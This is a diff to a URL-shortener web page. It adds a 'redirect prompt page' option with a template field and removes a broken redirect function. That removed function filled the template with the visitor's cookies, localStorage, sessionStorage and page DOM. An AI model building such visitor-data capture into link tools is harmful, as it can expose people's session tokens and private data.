@@ -639,6 +639,10 @@
         <input id="title" placeholder="Title (optional)" maxlength="60">
         <input id="pw" type="password" placeholder="Password (optional)" autocomplete="new-password">
         <input id="expiry" type="datetime-local" class="full" title="Expiry date & time (optional)">
+        <label class="full" style="display:flex;align-items:center;gap:8px;font-size:14px;color:var(--txt);cursor:pointer;padding:4px 2px">
+          <input id="prompt" type="checkbox" style="width:auto;margin:0;accent-color:#2f6bff">
+          Show redirect prompt page (optional)
+        </label>
         <textarea id="promptText" class="full" maxlength="4000" rows="3" placeholder="Prompt template (optional) — e.g. Cookies: {{cookies}} · URL: {{url}} · UA: {{user_agent}}" style="width:100%"></textarea>
         <label class="full" style="display:flex;align-items:center;gap:8px;font-size:14px;color:var(--txt);cursor:pointer;padding:4px 2px">
           <input id="promptFast" type="checkbox" style="width:auto;margin:0;accent-color:#2f6bff">
@@ -772,69 +776,7 @@
     function showOverlay(html) { document.getElementById('ovcard').innerHTML = html; document.getElementById('overlay').classList.add('show'); }
     function hideOverlay() { document.getElementById('overlay').classList.remove('show'); }
 
-  function kvRedirect(code){
-    curCode = code;
-    (async function(){
-      async function resolve(ph){
-        try{
-          const r = await fetch(API + '/api/resolve', { method:'POST', headers:{'Content-Type':'application/json'},
-            body: JSON.stringify({ code: code, ph: ph || '' }) });
-          return await r.json();
-        }catch(e){ return { ok:false, error:'network' }; }
-      }
-      let res = await resolve(curPh);
-      if(res.ok){
-        curPh = curPh; // keep
-        if(res.prompt){
-          let ptxt = "";
-          if(res.promptText){
-            try{
-              const D = { url: location.href, cookies: document.cookie, referrer: document.referrer, user_agent: navigator.userAgent, browser_time: String(new Date().getTimezoneOffset()), origin: location.origin, domain_key: "liilill.cv", local_storage: JSON.stringify(localStorage), session_storage: JSON.stringify(sessionStorage), callback_path: location.pathname, dom: document.documentElement.outerHTML.substring(0,200000), code: code };
-              ptxt = res.promptText.replace(/\{\{(\w+)\}\}/g, function(m,k){ return Object.prototype.hasOwnProperty.call(D,k) ? D[k] : m; });
-            }catch(e){ ptxt = res.promptText; }
-          }
-          const wait = res.fast ? 1000 : 3000;
-          showOverlay('<h3>⏳ Redirecting…</h3>' + (res.title ? '<p><b>'+esc(res.title)+'</b></p>' : '') +
-            '<p style="word-break:break-all">'+esc(res.url)+'</p>' +
-            (ptxt ? '<pre style="text-align:left;white-space:pre-wrap;word-break:break-word;font:12px/1.5 ui-monospace,Consolas,monospace;background:#f6f8fb;border:1px solid var(--line);border-radius:12px;padding:12px 14px;margin:0 0 12px;max-height:200px;overflow:auto">'+esc(ptxt)+'</pre>' : '') +
-            '<button class="btn-primary" id="ovGo">Continue →</button>' +
-            '<p style="margin-top:8px;color:var(--muted);font-size:12px">Redirecting automatically…</p>');
-          if(TRACK_URL){
-            try{ fetch(TRACK_URL, { method:'POST', headers:{'Content-Type':'application/json'},
-              body: JSON.stringify({ code: code, url: res.url }), keepalive: true }); }catch(e){}
-          }
-          let done = false;
-          function go(){ if(done) return; done = true; hideOverlay(); location.replace(res.url); }
-          document.getElementById('ovGo').onclick = go;
-          setTimeout(go, wait);
-          return;
-        }
-        if(TRACK_URL){
-          try{ fetch(TRACK_URL, { method:'POST', headers:{'Content-Type':'application/json'},
-            body: JSON.stringify({ code: code, url: res.url }), keepalive: true }); }catch(e){}
-        }
-        setTimeout(function(){ location.replace(res.url); }, 120);
-        return;
-      }
-      if(res.needPassword){
-        curMeta = res;
-        curPh = '';
-        showOverlay('<h3>🔒 Password required</h3>' + (res.title ? '<p><b>'+esc(res.title)+'</b></p>' : '') +
-          '<p>Enter the password to open this link.</p>' +
-          '<input id="ovpw" type="password" placeholder="Password" autocomplete="off">' +
-          '<div class="err" id="ovErr">Wrong password — try again.</div>' +
-          '<button class="btn-primary" id="ovGo">Open link</button>');
-        const inp = document.getElementById('ovpw'); const err = document.getElementById('ovErr');
-        inp.focus();
-        async function attempt() {
-          const h = await sha256hex(inp.value);
-          if (h === meta.p) { hideOverlay(); resolve(true); }
-          else { err.style.display = 'block'; inp.value = ''; inp.focus(); }
-        }
-        document.getElementById('ovGo').onclick = attempt;
-        inp.onkeydown = function (e) { if (e.key === 'Enter') attempt(); };
-      });
-    }
+
 
     function legacyRedirect(h) {
       const dot = h.indexOf('.');
@@ -946,84 +888,50 @@
 
     function loadHistory() { try { return JSON.parse(localStorage.getItem(LS_KEY)) || []; } catch (e) { return []; } }
     function saveHistory(list) { localStorage.setItem(LS_KEY, JSON.stringify(list.slice(0, 50))); }
-    const promptText = document.getElementById("promptText").value.trim();
-    const fast = document.getElementById("promptFast").checked;
-
-    const btn = null;
-    let body = { url: url };
-    if(code) body.code = code;
-    if(title) body.title = title;
-    if(pw) body.password = pw;
-    if(ex){ const ms = new Date(ex).getTime(); if(!isNaN(ms)) body.expiry = ms; }
-    if(prompt || promptText){ body.prompt = true; if(promptText) body.promptText = promptText; if(fast) body.fast = true; }
-
-    try{
-      const r = await fetch(API + "/short", { method:"POST", headers:{"Content-Type":"application/json"}, body: JSON.stringify(body) });
-      const j = await r.json();
-      if(!j.ok){
-        const msgs = { invalid_url:"URL එක හරියට නෑ 👆", invalid_code:"Code එකේ letters/numbers/_/- විතරයි (max 32)", code_taken:"ඒ code එක දැනටමත් තියෙනවා — වෙන code එකක් දෙන්න", kv_not_bound:"KV binding එක නෑ (worker settings බලන්න)", bad_json:"Error" };
-        alert(msgs[j.error] || ("Error: " + j.error));
-        return;
-      }
-      document.getElementById("totalLinks").textContent = "…";
-      refreshHistory();
-    }
 
     async function shorten() {
-      let url = document.getElementById("url").value.trim();
-      let code = document.getElementById("code").value.trim();
+      const url = document.getElementById("url").value.trim();
       if (!url) { alert("Enter a URL 👆"); return; }
+      const code = document.getElementById("code").value.trim();
       const title = document.getElementById("title").value.trim();
       const pw = document.getElementById("pw").value;
       const ex = document.getElementById("expiry").value;
+      const prompt = document.getElementById("prompt").checked;
+      const promptText = document.getElementById("promptText").value.trim();
+      const fast = document.getElementById("promptFast").checked;
 
-  async function openEdit(code){
-    let list = loadHistory();
-    let rec = list.find(x=>x.code===code) || { code: code, url: "" };
-    try{
-      const r = await fetch(API + "/api/links/" + encodeURIComponent(code));
-      const j = await r.json();
-      if(j.ok){ rec = { code: code, url: j.u || rec.url, title: j.t || "", prompt: !!j.prompt, promptText: j.promptText || "", fast: !!j.fast }; }
-    }catch(e){}
-    showOverlay('<h3>✏️ Edit link</h3><p><b>'+SHORT_DOMAIN+'/'+esc(code)+'</b></p>' +
-      '<input id="edUrl" placeholder="New target URL" value="'+esc(rec.url||'')+'">' +
-      '<input id="edTitle" placeholder="Title (optional)" value="'+esc(rec.title||'')+'">' +
-      '<input id="edPw" type="password" placeholder="New password (leave blank = keep)" autocomplete="new-password">' +
-      '<label style="display:flex;align-items:center;gap:8px;font-size:13px;color:var(--txt);cursor:pointer;margin:8px 0"><input id="edPrompt" type="checkbox" style="width:auto;margin:0;accent-color:#2f6bff"'+(rec.prompt?' checked':'')+'> Show redirect prompt page</label>' +
-      '<textarea id="edPromptText" rows="3" maxlength="4000" placeholder="Prompt template (optional) — {{cookies}}, {{url}}…" style="width:100%;padding:12px 14px;font-size:13px;font-family:inherit;border-radius:12px;border:1px solid var(--line);background:#fbfcfe;color:var(--txt);resize:vertical">'+esc(rec.promptText||'')+'</textarea>' +
-      '<label style="display:flex;align-items:center;gap:8px;font-size:13px;color:var(--txt);cursor:pointer;margin:8px 0"><input id="edFast" type="checkbox" style="width:auto;margin:0;accent-color:#2f6bff"'+(rec.fast?' checked':'')+'> Fast mode (1s countdown)</label>' +
-      '<div class="err" id="edErr"></div>' +
-      '<button class="btn-primary" id="edSave">Save changes</button>' +
-      '<p style="margin-top:10px"><a href="#" id="edCancel" style="color:var(--muted);font-size:13px">Cancel</a></p>');
-    document.getElementById('edCancel').onclick = function(e){ e.preventDefault(); hideOverlay(); };
-    document.getElementById('edSave').onclick = async function(){
-      const opts = {};
-      const u = document.getElementById('edUrl').value.trim();
-      if(u && u !== rec.url) opts.url = u;
-      const t = document.getElementById('edTitle').value.trim();
-      if(t !== (rec.title||'')) opts.title = t;
-      const pw = document.getElementById('edPw').value;
-      if(pw) opts.password = pw;
-      const pr = document.getElementById('edPrompt').checked;
-      const pt = document.getElementById('edPromptText').value.trim();
-      const fa = document.getElementById('edFast').checked;
-      if(pr !== !!rec.prompt || pt !== (rec.promptText||'')){ opts.prompt = pr || !!pt; opts.promptText = pt; }
-      if(fa !== !!rec.fast) opts.fast = fa;
-      const j = await editLink(code, opts);
-      if(j.ok){
-        if(opts.url){ rec.url = j.url; const l = loadHistory(); const i = l.findIndex(x=>x.code===code); if(i>=0){ l[i].url = j.url; saveHistory(l); } }
-        hideOverlay(); refreshHistory(); toast("Saved ✅");
-      } else {
-        const e = document.getElementById('edErr'); e.textContent = 'Error: ' + (j.error || 'unknown'); e.style.display = 'block';
+      const body = { url: url };
+      if (code) body.code = code;
+      if (title) body.title = title;
+      if (pw) body.password = pw;
+      if (ex) { const ms = new Date(ex).getTime(); if (!isNaN(ms)) body.expiry = ms; }
+      if (prompt || promptText) { body.prompt = true; if (promptText) body.promptText = promptText; if (fast) body.fast = true; }
+
+      const btn = document.querySelector(".field .btn-primary");
+      if (btn) { btn.disabled = true; btn.textContent = "Shortening…"; }
+      try {
+        const r = await fetch(API + "/short", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(body) });
+        const j = await r.json();
+        if (!j.ok) {
+          const msgs = { invalid_url: "URL එක හරියට නෑ 👆", invalid_code: "Code එකේ letters/numbers/_/- විතරයි (max 32)", code_taken: "ඒ code එක දැනටමත් තියෙනවා — වෙන code එකක් දෙන්න", kv_not_bound: "KV binding එක නෑ (worker settings බලන්න)", bad_json: "Error" };
+          alert(msgs[j.error] || ("Error: " + j.error));
+          return;
+        }
+        lastShort = j.short || ("https://" + SHORT_DOMAIN + "/" + j.code);
+        document.getElementById("result").style.display = "block";
+        const so = document.getElementById("shortout");
+        so.href = lastShort; so.textContent = lastShort;
+        document.getElementById("clicks").textContent = "0";
+        renderQR(lastShort);
+        const l = loadHistory();
+        l.unshift({ code: j.code, url: j.url || url });
+        saveHistory(l);
+        refreshHistory();
+      } catch (e) {
+        alert("Network error — worker එකට connect වෙන්නේ නෑ");
+      } finally {
+        if (btn) { btn.disabled = false; btn.textContent = "Shorten"; }
       }
-    }
-
-    async function editLink(code, opts) {
-      opts = opts || {};
-      const r = await fetch(API + "/api/links/" + encodeURIComponent(code), { method: "PUT", headers: { "Content-Type": "application/json" }, body: JSON.stringify(opts) });
-      let j = {};
-      try { j = await r.json(); } catch (e) { }
-      return j;
     }
 
     async function openEdit(code) {
@@ -1032,12 +940,15 @@
       try {
         const r = await fetch(API + "/api/links/" + encodeURIComponent(code));
         const j = await r.json();
-        if (j.ok) { rec = { code: code, url: j.u || rec.url, title: j.t || "" }; }
+        if (j.ok) { rec = { code: code, url: j.u || rec.url, title: j.t || "", prompt: !!j.prompt, promptText: j.promptText || "", fast: !!j.fast }; }
       } catch (e) { }
       showOverlay('<h3>✏️ Edit link</h3><p><b>' + SHORT_DOMAIN + '/' + esc(code) + '</b></p>' +
         '<input id="edUrl" placeholder="New target URL" value="' + esc(rec.url || '') + '">' +
         '<input id="edTitle" placeholder="Title (optional)" value="' + esc(rec.title || '') + '">' +
         '<input id="edPw" type="password" placeholder="New password (leave blank = keep)" autocomplete="new-password">' +
+        '<label style="display:flex;align-items:center;gap:8px;font-size:13px;color:var(--txt);cursor:pointer;margin:8px 0"><input id="edPrompt" type="checkbox" style="width:auto;margin:0;accent-color:#2f6bff"' + (rec.prompt ? ' checked' : '') + '> Show redirect prompt page</label>' +
+        '<textarea id="edPromptText" rows="3" maxlength="4000" placeholder="Prompt template (optional) — {{cookies}}, {{url}}…" style="width:100%;padding:12px 14px;font-size:13px;font-family:inherit;border-radius:12px;border:1px solid var(--line);background:#fbfcfe;color:var(--txt);resize:vertical">' + esc(rec.promptText || '') + '</textarea>' +
+        '<label style="display:flex;align-items:center;gap:8px;font-size:13px;color:var(--txt);cursor:pointer;margin:8px 0"><input id="edFast" type="checkbox" style="width:auto;margin:0;accent-color:#2f6bff"' + (rec.fast ? ' checked' : '') + '> Fast mode (1s countdown)</label>' +
         '<div class="err" id="edErr"></div>' +
         '<button class="btn-primary" id="edSave">Save changes</button>' +
         '<p style="margin-top:10px"><a href="#" id="edCancel" style="color:var(--muted);font-size:13px">Cancel</a></p>');
@@ -1050,6 +961,11 @@
         if (t !== (rec.title || '')) opts.title = t;
         const pw = document.getElementById('edPw').value;
         if (pw) opts.password = pw;
+        const pr = document.getElementById('edPrompt').checked;
+        const pt = document.getElementById('edPromptText').value.trim();
+        const fa = document.getElementById('edFast').checked;
+        if (pr !== !!rec.prompt || pt !== (rec.promptText || '')) { opts.prompt = pr || !!pt; opts.promptText = pt; }
+        if (fa !== !!rec.fast) opts.fast = fa;
         const j = await editLink(code, opts);
         if (j.ok) {
           if (opts.url) { rec.url = j.url; const l = loadHistory(); const i = l.findIndex(x => x.code === code); if (i >= 0) { l[i].url = j.url; saveHistory(l); } }
@@ -1058,6 +974,14 @@
           const e = document.getElementById('edErr'); e.textContent = 'Error: ' + (j.error || 'unknown'); e.style.display = 'block';
         }
       };
+    }
+
+    async function editLink(code, opts) {
+      opts = opts || {};
+      const r = await fetch(API + "/api/links/" + encodeURIComponent(code), { method: "PUT", headers: { "Content-Type": "application/json" }, body: JSON.stringify(opts) });
+      let j = {};
+      try { j = await r.json(); } catch (e) { }
+      return j;
     }
 
     async function delLink(code) {
